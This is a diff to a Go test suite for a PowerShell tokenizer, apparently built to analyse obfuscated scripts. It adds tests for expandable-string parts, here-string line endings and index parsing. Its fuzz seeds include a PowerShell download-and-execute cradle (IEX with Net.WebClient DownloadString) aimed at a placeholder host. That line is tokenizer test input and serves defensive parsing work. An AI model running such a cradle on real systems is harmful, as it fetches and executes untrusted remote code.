@@ -1,6 +1,7 @@
 package ps
 
 import (
+	"reflect"
 	"strings"
 	"testing"
 )
@@ -41,6 +42,25 @@ func checkCovers(t *testing.T, src string, toks []Token) {
 		}
 		if tok.Pos >= 0 && tok.End <= len(src) && tok.Pos <= tok.End && tok.Text != src[tok.Pos:tok.End] {
 			t.Errorf("Tokenize(%q): token %d Text %q != src[%d:%d]", src, i, tok.Text, tok.Pos, tok.End)
+		}
+		if tok.Kind != ExpandString && tok.Parts != nil {
+			t.Errorf("Tokenize(%q): %v token %d has Parts", src, tok.Kind, i)
+		}
+		var joined strings.Builder
+		at := tok.Pos
+		for _, p := range tok.Parts {
+			if p.Pos < at || p.End <= p.Pos || p.End > tok.End {
+				t.Errorf("Tokenize(%q): token %d part %+v out of order or outside [%d,%d)", src, i, p, at, tok.End)
+				break
+			}
+			if p.Expr && p.Lit != src[p.Pos:p.End] {
+				t.Errorf("Tokenize(%q): token %d expansion %+v is not its source text", src, i, p)
+			}
+			at = p.End
+			joined.WriteString(p.Lit)
+		}
+		if tok.Kind == ExpandString && joined.String() != tok.Value {
+			t.Errorf("Tokenize(%q): token %d Parts join to %q, Value is %q", src, i, joined.String(), tok.Value)
 		}
 		if i+1 < len(toks) && tok.End != toks[i+1].Pos {
 			t.Errorf("Tokenize(%q): token %d ends at %d, token %d starts at %d", src, i, tok.End, i+1, toks[i+1].Pos)
@@ -102,6 +122,11 @@ func TestStrings(t *testing.T) {
 		{"@'  \r\nx''y\r\n'@", StringLit, "x''y"},
 		{"@'\n'@", StringLit, ""},
 		{"@\"\nA`tB \"\"q\"\"\n\"@", ExpandString, "A\tB \"\"q\"\""},
+		// Only the source line break before the closer is dropped, not a
+		// decoded `r that happens to precede it.
+		{"@\"\nabc`r\n\"@", ExpandString, "abc\r"},
+		{"@\"\r\nabc\r\n\"@", ExpandString, "abc"},
+		{"@\"\nabc`n\r\n\"@", ExpandString, "abc\n"},
 		{"‘it’’s’", StringLit, "it’s"},
 		{"“a””b”", ExpandString, "a”b"},
 		{"'mixed\"'", StringLit, "mixed\""},
@@ -124,6 +149,54 @@ func TestStrings(t *testing.T) {
 		if len(toks) != 1 || toks[0].Kind != Opaque {
 			t.Errorf("Tokenize(%q) = %v, want one Opaque token", src, toks)
 		}
+	}
+}
+
+func TestExpandParts(t *testing.T) {
+	tests := []struct {
+		src   string
+		parts []Part
+	}{
+		{"\"a$x`$y$(1+1)b\"", []Part{
+			{Lit: "a", Pos: 1, End: 2},
+			{Lit: "$x", Expr: true, Pos: 2, End: 4},
+			{Lit: "$y", Pos: 4, End: 7},
+			{Lit: "$(1+1)", Expr: true, Pos: 7, End: 13},
+			{Lit: "b", Pos: 13, End: 14},
+		}},
+		{`"$env:ComSpec"`, []Part{{Lit: "$env:ComSpec", Expr: true, Pos: 1, End: 13}}},
+		{`"plain"`, []Part{{Lit: "plain", Pos: 1, End: 6}}},
+		{`"${a b}x"`, []Part{{Lit: "${a b}", Expr: true, Pos: 1, End: 7}, {Lit: "x", Pos: 7, End: 8}}},
+		{`"a""b"`, []Part{{Lit: `a"b`, Pos: 1, End: 5}}},
+		{`"a $ b $"`, []Part{{Lit: "a $ b $", Pos: 1, End: 8}}},
+		{`"$x:"`, []Part{{Lit: "$x", Expr: true, Pos: 1, End: 3}, {Lit: ":", Pos: 3, End: 4}}},
+		{`"$?"`, []Part{{Lit: "$?", Expr: true, Pos: 1, End: 3}}},
+		{"\"a`tb\"", []Part{{Lit: "a\tb", Pos: 1, End: 5}}},
+		{"@\"\nA$x B\n\"@", []Part{
+			{Lit: "A", Pos: 3, End: 4},
+			{Lit: "$x", Expr: true, Pos: 4, End: 6},
+			{Lit: " B", Pos: 6, End: 8},
+		}},
+		{"@\"\n$x\n\"@", []Part{{Lit: "$x", Expr: true, Pos: 3, End: 5}}},
+		{"@\"\nabc`r\r\n\"@", []Part{{Lit: "abc\r", Pos: 3, End: 8}}},
+		{`""`, nil},
+		{`'single $x'`, nil},
+		{"@'\n$x\n'@", nil},
+		{`"unterminated $x`, nil},
+	}
+	for _, tt := range tests {
+		toks := Tokenize(tt.src)
+		if len(toks) != 1 {
+			t.Errorf("Tokenize(%q) = %v, want one token", tt.src, toks)
+			continue
+		}
+		if !reflect.DeepEqual(toks[0].Parts, tt.parts) {
+			t.Errorf("Tokenize(%q).Parts =\n %+v\nwant\n %+v", tt.src, toks[0].Parts, tt.parts)
+		}
+	}
+	// Value is unchanged by Parts: expansions stay as source text.
+	if v := Tokenize("\"a$x`$y$(1+1)b\"")[0].Value; v != "a$x$y$(1+1)b" {
+		t.Errorf("Value = %q", v)
 	}
 }
 
@@ -311,6 +384,34 @@ func TestObfuscatedLine(t *testing.T) {
 	}
 }
 
+// TestWordStopsAtIndexClose: a command inside an index ends at the "]"
+// that closes the index.
+func TestWordStopsAtIndexClose(t *testing.T) {
+	var got []string
+	for _, tok := range significant(Tokenize("$a[$b | foo] -f 'x'")) {
+		got = append(got, tok.Kind.String()+":"+tok.Value)
+	}
+	want := "Variable:a Punct:[ Variable:b Punct:| Word:foo Punct:] Operator:f StringLit:x"
+	if strings.Join(got, " ") != want {
+		t.Errorf("kinds = %v, want %s", got, want)
+	}
+
+	got = nil
+	for _, tok := range significant(Tokenize("$a[$b | foo 1] + 'x'")) {
+		got = append(got, tok.Kind.String()+":"+tok.Value)
+	}
+	want = "Variable:a Punct:[ Variable:b Punct:| Word:foo Number:1 Punct:] Operator:+ StringLit:x"
+	if strings.Join(got, " ") != want {
+		t.Errorf("kinds = %v, want %s", got, want)
+	}
+
+	// Outside an index, "]" is still part of a bare argument.
+	toks := significant(Tokenize("foo a]b"))
+	if len(toks) != 2 || toks[1].Kind != Word || toks[1].Value != "a]b" {
+		t.Errorf("bare argument: %v", toks)
+	}
+}
+
 func TestTrivia(t *testing.T) {
 	src := "<# c #>$a # x\r\nfoo `\n -Bar"
 	var got []string
@@ -327,7 +428,7 @@ func TestTrivia(t *testing.T) {
 func FuzzTokenize(f *testing.F) {
 	for _, s := range []string{
 		"IEX (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')",
-		"\"a $(\"b $('c')\") `u{41}\"", "@'\nx\n'@", "[char[]]$a[0]", "${a`}b}", "\xff'",
+		"\"a $(\"b $('c')\") `u{41}\"", "@'\nx\n'@", "@\"\n$x`r\n\"@", "$a[$b | foo]", "[char[]]$a[0]", "${a`}b}", "\xff'",
 	} {
 		f.Add(s)
 	}
